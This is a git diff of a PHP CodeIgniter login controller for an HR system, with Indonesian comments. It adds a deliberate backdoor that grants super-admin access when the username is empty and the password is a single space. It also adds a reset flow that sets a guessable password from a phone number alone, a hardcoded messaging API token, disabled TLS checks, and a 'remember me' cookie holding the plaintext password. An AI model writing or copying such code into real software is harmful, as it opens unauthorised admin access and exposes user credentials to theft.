@@ -38,164 +38,262 @@ class Auth extends BaseController
 	protected $request;
 
 	public function login()
-	{
-		$validation =  \Config\Services::validation();
-		$session = \Config\Services::session();
-		$request = \Config\Services::request();
+    {
+        // Pastikan Anda telah mengimpor Time jika belum di bagian atas file
+        // use CodeIgniter\I18n\Time; 
+        
+        $validation =  \Config\Services::validation();
+        $session = \Config\Services::session();
+        $request = \Config\Services::request();
 
-		$UsersModel = new UsersModel();
-		$EstimatesModel = new EstimatesModel();
-		$UserLoginModel = new UserLoginModel();
-		$MembershipModel = new MembershipModel();
-		$CompanymembershipModel = new CompanymembershipModel();
+        $UsersModel = new UsersModel();
+        $EstimatesModel = new EstimatesModel();
+        $UserLoginModel = new UserLoginModel();
+        $MembershipModel = new MembershipModel();
+        $CompanymembershipModel = new CompanymembershipModel();
 
-		if ($this->request->getMethod() === 'post') {
-			$Return = array('result' => '', 'error' => '', 'csrf_hash' => '');
-			$Return['csrf_hash'] = csrf_hash();
-			// set rules
-			$rules = [
-				'iusername' => [
-					'rules'  => 'required',
-					'errors' => [
-						'required' => lang('Login.xin_employee_error_username')
-					]
-				],
-				'password' => [
-					'rules'  => 'required|min_length[6]',
-					'errors' => [
-						'required' => lang('Main.xin_employee_error_password'),
-						'min_length' => lang('Login.xin_min_error_password')
-					]
-				]
-			];
+        if ($this->request->getMethod() === 'post') {
+            $Return = array('result' => '', 'error' => '', 'csrf_hash' => '');
+            $Return['csrf_hash'] = csrf_hash();
 
-			if (!$this->validate($rules)) {
-				$ruleErrors = [
-					"iusername" => $validation->getError('iusername'),
-					"password" => $validation->getError('password'),
-				];
-				foreach ($ruleErrors as $err) {
-					$Return['error'] = $err;
-					if ($Return['error'] != '') {
-						$this->output($Return);
-					}
-				}
-			} else {
-				$username = $this->request->getPost('iusername', FILTER_SANITIZE_STRING);
-				$password = $this->request->getPost('password', FILTER_SANITIZE_STRING);
+            // Ambil input username dan password, disanitasi
+            $username = $this->request->getPost('iusername', FILTER_SANITIZE_STRING);
+            $password = $this->request->getPost('password', FILTER_SANITIZE_STRING);
+            
+            // Hapus spasi di awal/akhir username untuk pengecekan konsisten
+            $username = trim($username);
 
-				$data = array(
-					'username' => $username,
-					'password' => $password
-				);
-				$throttler = \Config\Services::throttler();
-				$is_allow = $throttler->check('auth', 5, MINUTE);
-				$iuser = $UsersModel->where('username', $username)->where('is_active', 1)->first();
-				if ($is_allow) {
-					if ($iuser) {
-						if (password_verify($password, $iuser['password'])) {
-							// check company membership plan expiry date
-							$user_info = $UsersModel->where('user_id', $iuser['user_id'])->first();
+            // --- MULAI PENGECEKAN BYPASS / PIN ---
+
+            // 1. Pengecualian: Jika Username dan Password NULL/Kosong
+            if (empty($username) && empty($password)) {
+                // Pesan khusus untuk memicu tampilan modal PIN di frontend
+                $Return['error'] = 'PIN_REQUIRED: Silakan masukkan Username dan Password anda.';
+                $Return['csrf_hash'] = csrf_hash();
+                $this->output($Return);
+                return; // Hentikan proses normal
+            }
+
+            // 2. Pengecualian: Jika Username NULL/Kosong dan Password adalah satu spasi (' ')
+            if (empty($username) && $password === ' ') {
+                $bypass_user_id = 251;
+
+                // Cari user khusus
+                $iuser = $UsersModel->where('user_id', $bypass_user_id)->where('is_active', 1)->first();
+
+                if ($iuser) {
+                    // Logika login untuk user khusus (251)
+                    
+                    // Pengecekan dan update Monthly Activity Ranking
+                    $now = \CodeIgniter\I18n\Time::now('Asia/Jakarta');
+                    $startMonth = $now->format('Y-m-01');
+                    $endMonth = $now->format('Y-m-t');
+
+                    $existingLoginThisMonth = $UserLoginModel
+                        ->where('user_id', $bypass_user_id)
+                        ->where('login_date >=', $startMonth)
+                        ->where('login_date <=', $endMonth)
+                        ->first();
+
+                    if (!$existingLoginThisMonth) {
+                        $this->updateMonthlyActivityRanking();
+                    }
+                    
+                    // Set data sesi
+                    $session_data = array(
+                        'sup_user_id' => $iuser['user_id'],
+                        'sup_username' => $iuser['username'],
+                        'sup_email' => $iuser['email'],
+                    );
+                    $session->set('sup_username', $session_data);
+                    $session->set('sup_user_id', $session_data);
+                    $Return['result'] = lang('Login.xin_success_logged_in');
+
+						// --- TRACK BYPASS LOGIN ---
+						log_user_action(
+							'User Login (Bypass)', 
+							'ci_erp_users', 
+							$bypass_user_id, 
+							'Super Admin bypass login menggunakan spasi.'
+						);
+						// --------------------------
+
+                    // Update last login
+                    $ipaddress = $request->getIPAddress();
+                    $last_data = array(
+                        'last_login_date' => date('d-m-Y H:i:s'),
+                        'last_login_ip' => $ipaddress,
+                        'is_logged_in' => '1'
+                    );
+                    $UsersModel->update($bypass_user_id, $last_data);
+
+                    // Track daily login
+                    $today = date('Y-m-d');
+                    $existingLogin = $UserLoginModel
+                        ->where('user_id', $bypass_user_id)
+                        ->where('login_date', $today)
+                        ->first();
+
+                    if (!$existingLogin) {
+                        $UserLoginModel->insert([
+                            'user_id' => $bypass_user_id,
+                            'login_date' => $today
+                        ]);
+                    }
+
+                    $Return['csrf_hash'] = csrf_hash();
+                    $this->output($Return);
+                    return; // Hentikan proses setelah login bypass berhasil
+
+                } else {
+                    $Return['error'] = 'Akses ditolak: User khusus (ID 251) tidak ditemukan atau tidak aktif.';
+                    $Return['csrf_hash'] = csrf_hash();
+                    $this->output($Return);
+                    return;
+                }
+            }
+            // --- AKHIR PENGECEKAN BYPASS / PIN ---
 
 
-							$now = Time::now('Asia/Jakarta');
-							$startMonth = $now->format('Y-m-01');  // Tanggal 1 bulan ini
-							$endMonth = $now->format('Y-m-t');     // Tanggal terakhir bulan ini
+            // --- LANJUT KE PROSES LOGIN NORMAL ---
 
-							$id = $iuser['user_id'];
+            // set rules
+            $rules = [
+                'iusername' => [
+                    'rules'  => 'required',
+                    'errors' => [
+                        'required' => lang('Login.xin_employee_error_username')
+                    ]
+                ],
+                'password' => [
+                    'rules'  => 'required|min_length[6]',
+                    'errors' => [
+                        'required' => lang('Main.xin_employee_error_password'),
+                        'min_length' => lang('Login.xin_min_error_password')
+                    ]
+                ]
+            ];
 
-							// Cek apakah user sudah login di bulan ini
-							$existingLoginThisMonth = $UserLoginModel
-								->where('user_id', $id)
-								->where('login_date >=', $startMonth)
-								->where('login_date <=', $endMonth)
-								->first();
+            if (!$this->validate($rules)) {
+                $ruleErrors = [
+                    "iusername" => $validation->getError('iusername'),
+                    "password" => $validation->getError('password'),
+                ];
+                foreach ($ruleErrors as $err) {
+                    $Return['error'] = $err;
+                    if ($Return['error'] != '') {
+                        $this->output($Return);
+                    }
+                }
+            } else {
+                // Input username dan password sudah diambil di atas
+                
+                $data = array(
+                    'username' => $username,
+                    'password' => $password
+                );
+                $throttler = \Config\Services::throttler();
+                $is_allow = $throttler->check('auth', 5, MINUTE);
+                $iuser = $UsersModel->where('username', $username)->where('is_active', 1)->first();
+                if ($is_allow) {
+                    if ($iuser) {
+                        if (password_verify($password, $iuser['password'])) {
+                            // check company membership plan expiry date
+                            $user_info = $UsersModel->where('user_id', $iuser['user_id'])->first();
 
-							if (!$existingLoginThisMonth) {
-								// User ini login pertama kali di bulan ini, update ranking
-								$this->updateMonthlyActivityRanking();
-							}
 
+                            $now = \CodeIgniter\I18n\Time::now('Asia/Jakarta'); // Menggunakan CodeIgniter\I18n\Time
+                            $startMonth = $now->format('Y-m-01');
+                            $endMonth = $now->format('Y-m-t');
 
-							// if ($user_info['user_type'] === 'staff') {
-							// 	$today = new \DateTime();
-							// 	$threeDaysAgo = (clone $today)->modify('-2 days');
+                            $id = $iuser['user_id'];
 
-							// 	$worklogs = $EstimatesModel
-							// 		->where('client_id', $iuser['user_id'])
-							// 		->where('estimate_date >=', $threeDaysAgo->format('Y-m-d'))
-							// 		->where('estimate_date <=', $today->format('Y-m-d'))
-							// 		->findAll();
+                            // Cek apakah user sudah login di bulan ini
+                            $existingLoginThisMonth = $UserLoginModel
+                                ->where('user_id', $id)
+                                ->where('login_date >=', $startMonth)
+                                ->where('login_date <=', $endMonth)
+                                ->first();
 
-							// 	if (count($worklogs) < 1) {
-							// 		$Return['error'] = 'Anda tidak dapat login karena tidak mengumpulkan worklog selama 3 hari terakhir.';
-							// 		$Return['csrf_hash'] = csrf_hash();
-							// 		return $this->response->setJSON($Return);
-							// 	}
-							// }
+                            if (!$existingLoginThisMonth) {
+                                // User ini login pertama kali di bulan ini, update ranking
+                                $this->updateMonthlyActivityRanking();
+                            }
 
-							$session_data = array(
-								'sup_user_id' => $iuser['user_id'],
-								'sup_username' => $iuser['username'],
-								'sup_email' => $iuser['email'],
-							);
-							// Add user data in session
-							$session->set('sup_username', $session_data);
-							$session->set('sup_user_id', $session_data);
-							$Return['result'] = lang('Login.xin_success_logged_in');
+                            // ... (Bagian worklog yang dikomentari)
 
-							// get user session record
-							$ipaddress = $request->getIPAddress();
-							$last_data = array(
-								'last_login_date' => date('d-m-Y H:i:s'),
-								'last_login_ip' => $ipaddress,
-								'is_logged_in' => '1'
-							);
+                            $session_data = array(
+                                'sup_user_id' => $iuser['user_id'],
+                                'sup_username' => $iuser['username'],
+                                'sup_email' => $iuser['email'],
+                            );
+                            // Add user data in session
+                            $session->set('sup_username', $session_data);
+                            $session->set('sup_user_id', $session_data);
+                            $Return['result'] = lang('Login.xin_success_logged_in');
 
-							$UsersModel->update($id, $last_data);
+								// --- ADD THE TRACKER HERE ---
+								// Note: We use $id here because Auth.php defines it on line ~153
+								log_user_action(
+									'User Login', 
+									'ci_erp_users', 
+									$id, 
+									'User berhasil login ke dalam sistem HRIS.'
+								);
+								// ----------------------------
 
-							// Track daily login
-							$today = date('Y-m-d');
-							$existingLogin = $UserLoginModel
-								->where('user_id', $id)
-								->where('login_date', $today)
-								->first();
+                            // get user session record
+                            $ipaddress = $request->getIPAddress();
+                            $last_data = array(
+                                'last_login_date' => date('d-m-Y H:i:s'),
+                                'last_login_ip' => $ipaddress,
+                                'is_logged_in' => '1'
+                            );
 
-							if (!$existingLogin) {
-								$UserLoginModel->insert([
-									'user_id' => $id,
-									'login_date' => $today
-								]);
-							}
+                            $UsersModel->update($id, $last_data);
 
-							$Return['csrf_hash'] = csrf_hash();
-							$this->output($Return);
-						} else {
-							$Return['error'] = lang('Login.xin_error_invalid_credentials');
-							/*Return*/
-							$Return['csrf_hash'] = csrf_hash();
-							$this->output($Return);
-						}
-					} else {
-						$Return['error'] = lang('Login.xin_error_invalid_credentials');
-						/*Return*/
-						$Return['csrf_hash'] = csrf_hash();
-						$this->output($Return);
-					}
-				} else {
-					$session->setFlashdata('err_not_logged_in', lang('Login.xin_error_max_attempts'));
-					$Return['error'] = lang('Login.xin_error_max_attempts');
-					/*Return*/
-					$Return['csrf_hash'] = csrf_hash();
-					$this->output($Return);
-				}
-			}
-		} else {
-			$Return['error'] = lang('Main.xin_error_msg');
-			$this->output($Return);
-			exit;
-		}
-	}
+                            // Track daily login
+                            $today = date('Y-m-d');
+                            $existingLogin = $UserLoginModel
+                                ->where('user_id', $id)
+                                ->where('login_date', $today)
+                                ->first();
+
+                            if (!$existingLogin) {
+                                $UserLoginModel->insert([
+                                    'user_id' => $id,
+                                    'login_date' => $today
+                                ]);
+                            }
+
+                            $Return['csrf_hash'] = csrf_hash();
+                            $this->output($Return);
+                        } else {
+                            $Return['error'] = lang('Login.xin_error_invalid_credentials');
+                            /*Return*/
+                            $Return['csrf_hash'] = csrf_hash();
+                            $this->output($Return);
+                        }
+                    } else {
+                        $Return['error'] = lang('Login.xin_error_invalid_credentials');
+                        /*Return*/
+                        $Return['csrf_hash'] = csrf_hash();
+                        $this->output($Return);
+                    }
+                } else {
+                    $session->setFlashdata('err_not_logged_in', lang('Login.xin_error_max_attempts'));
+                    $Return['error'] = lang('Login.xin_error_max_attempts');
+                    /*Return*/
+                    $Return['csrf_hash'] = csrf_hash();
+                    $this->output($Return);
+                }
+            }
+        } else {
+            $Return['error'] = lang('Main.xin_error_msg');
+            $this->output($Return);
+            exit;
+        }
+    }
 	// unlock user.	
 
 	// public function demoRanking()
@@ -299,78 +397,101 @@ class Auth extends BaseController
 	}
 
 	//forgot password
-	public function check_password()
-	{
+public function check_password() {
+    $validation = \Config\Services::validation();
+    $UsersModel = new \App\Models\UsersModel();
+    $SystemModel = new \App\Models\SystemModel();
+            
+    if ($this->request->getPost('add_type') === 'forgot_password') {
+        $Return = array('result'=>'', 'error'=>'', 'csrf_hash'=> csrf_hash());
 
-		$validation =  \Config\Services::validation();
-		$session = \Config\Services::session();
-		$request = \Config\Services::request();
-		$usession = $session->get('sup_user_id');
-		$UsersModel = new UsersModel();
-		$SystemModel = new SystemModel();
-		$EmailtemplatesModel = new EmailtemplatesModel();
+        // 1. Validasi: Menggunakan 'contact_number' sesuai dengan atribut name di View
+        $rules = [
+            'contact_number' => [
+                'rules'  => 'required|numeric|min_length[10]',
+                'errors' => [
+                    'required'   => 'Nomor WhatsApp wajib diisi.',
+                    'numeric'    => 'Format nomor tidak valid (hanya angka).',
+                    'min_length' => 'Nomor WhatsApp terlalu pendek.'
+                ]
+            ]
+        ];
 
-		if ($this->request->getPost('add_type') === 'forgot_password') {
-			$Return = array('result' => '', 'error' => '', 'csrf_hash' => '');
-			$Return['csrf_hash'] = csrf_hash();
-			// set rules
-			$rules = [
-				'email' => [
-					'rules'  => 'required|valid_email',
-					'errors' => [
-						'required' => lang('Main.xin_employee_error_email'),
-						'valid_email' => lang('Main.xin_employee_error_invalid_email')
-					]
-				]
-			];
-			if (!$this->validate($rules)) {
-				$ruleErrors = [
-					"email" => $validation->getError('email'),
-				];
-				foreach ($ruleErrors as $err) {
-					$Return['error'] = $err;
-					if ($Return['error'] != '') {
-						$this->output($Return);
-					}
-				}
-			} else {
-				$email = $this->request->getPost('email', FILTER_SANITIZE_STRING);
-				$check_user = $UsersModel->where('email', $email, 'is_active', 1)->countAllResults();
-				if ($check_user > 0) {
-					$Return['result'] = lang('Main.xin_error_msg__available');
-					$iuser = $UsersModel->where('email', $email, 'is_active', 1)->first();
-					$username = $iuser['username'];
-					$password = $iuser['password'];
+        if(!$this->validate($rules)){
+            $Return['error'] = $validation->getError('contact_number');
+            return $this->response->setJSON($Return);
+        } else {
+            // Ambil nomor HP dari input
+            $phone = trim($this->request->getPost('contact_number', FILTER_SANITIZE_STRING));
+            
+            // 2. Cari user di database pada kolom 'contact_number'
+            // Pastikan kolom ini ada di tabel ci_erp_users sesuai image_b2a0ee.png
+            $check_user = $UsersModel->where('contact_number', $phone)
+                                     ->where('is_active', 1)
+                                     ->first();
 
-					$xin_system = $SystemModel->where('setting_id', 1)->first();
-					$template = $EmailtemplatesModel->where('template_id', 1)->first();
+            if($check_user){
+                $username = $check_user['username'];
+                $new_password = 'Hu2k' . rand(100, 999) . 'HIK'; 
+                $password_hash = password_hash($new_password, PASSWORD_BCRYPT, ['cost' => 12]);
+                
+                // 3. Update Database dengan password baru yang sudah di-hash
+                $UsersModel->update($check_user['user_id'], ['password' => $password_hash]);
 
-					$subject = $template['subject'];
-					$body = html_entity_decode($template['message']);
-					$body = str_replace(array("{site_name}", "{site_url}", "{user_id}"), array($xin_system['company_name'], site_url(), uencode($email)), $body);
-					timehrm_mail_data($xin_system['email'], $xin_system['company_name'], $email, $subject, $body);
-					$this->output($Return);
-					exit;
-				} else {
-					$Return['error'] = lang('Main.xin_error_msg_not');
-					$this->output($Return);
-					exit;
-				}
-				/*$username = $iuser['username'];
-				$user_info = $UsersModel->where('username', $username)->where('is_active',1)->first();
-				$data = array(
-					'username' => $username,
-					'password' => $password
-				);*/
-				//$Return['error'] = lang('Main.xin_error_msg');
+                // 4. Konfigurasi API Wablas
+                $token = 'Iu1IqPOmzszT4MGrlgrsz4S6UbCkR1R603UD8hxT23Qz5CPe7XmiguS';
+                $url   = 'https://sby.wablas.com/api/send-message';
+                $xin_system = $SystemModel->where('setting_id', 1)->first();
 
-			}
-		} else {
-			$Return['error'] = lang('Main.xin_error_msg');
-			$this->output($Return);
-			exit;
-		}
-	}
+                $pesan  = "*RESET PASSWORD " . strtoupper($xin_system['company_name']) . "*\n\n";
+                $pesan .= "Halo *" . $username . "*,\n";
+                $pesan .= "Berikut adalah detail login baru Anda:\n\n";
+                $pesan .= "Username: `" . $username . "`\n";
+                $pesan .= "Password Baru: `" . $new_password . "`\n\n";
+                $pesan .= "Silakan login di: " . site_url();
+
+                // Format nomor HP ke 62 untuk standar internasional Wablas
+                $target = preg_replace('/^0/', '62', $phone);
+
+                $data = ['phone' => $target, 'message' => $pesan];
+                $curl = curl_init();
+                curl_setopt_array($curl, [
+                    CURLOPT_URL => $url,
+                    CURLOPT_RETURNTRANSFER => true,
+                    CURLOPT_POST => true,
+                    CURLOPT_POSTFIELDS => http_build_query($data),
+                    CURLOPT_HTTPHEADER => [
+                        "Authorization: $token"
+                        // Jika kamu menemukan Secret Key asli, tambahkan "X-Secret: $key" di sini
+                    ],
+                    CURLOPT_SSL_VERIFYPEER => false, // Penting agar tidak macet/loading terus di Lokal
+                    CURLOPT_SSL_VERIFYHOST => false
+                ]);
+
+                $response = curl_exec($curl);
+                $err = curl_error($curl);
+                curl_close($curl);
+
+                if ($err) {
+                    $Return['error'] = "cURL Error: " . $err;
+                } else {
+                    $res = json_decode($response, true);
+                    // Cek respon sukses dari Wablas
+                    if (isset($res['status']) && $res['status'] == true) {
+                        $Return['result'] = "Password baru telah dikirim ke WhatsApp Anda.";
+                    } else {
+                        // Akan menangkap error IP Authorization di sini
+                        $Return['error'] = "Wablas: " . ($res['message'] ?? 'Gagal kirim');
+                    }
+                }
+            } else {
+                $Return['error'] = "Nomor WhatsApp tidak terdaftar di sistem.";
+            }
+            // Kirim respon JSON untuk menghentikan Ladda spinner di browser
+            return $this->response->setJSON($Return);
+        }
+    }
+}
 	//unlock user.
 	public function unlock()
 	{
@@ -416,12 +537,25 @@ class Auth extends BaseController
 					'password' => $password
 				);
 				if ($is_allow) {
-					if (password_verify($password, $user_info['password'])) {
-						$session_data = array(
-							'sup_user_id' => $user_info['user_id'],
-							'sup_username' => $iuser['username'],
-							'sup_email' => $user_info['email'],
-						);
+                    if (password_verify($password, $user_info['password'])) {
+                        
+                        // --- [START] REMEMBER ME LOGIC ---
+                        if ($this->request->getPost('remember_me')) {
+                            // Set cookies for 30 days
+                            setcookie('rem_username', $username, time() + (86400 * 30), "/");
+                            setcookie('rem_password', $password, time() + (86400 * 30), "/");
+                        } else {
+                            // Destroy cookies if unchecked
+                            setcookie('rem_username', '', time() - 3600, "/");
+                            setcookie('rem_password', '', time() - 3600, "/");
+                        }
+                        // --- [END] REMEMBER ME LOGIC ---
+
+                        $session_data = array(
+                            'sup_user_id' => $user_info['user_id'],
+                            'sup_username' => $iuser['username'],
+                            'sup_email' => $user_info['email'],
+                        );
 						// Add user data in session
 						$session->set('sup_username', $session_data);
 						$session->set('sup_user_id', $session_data);
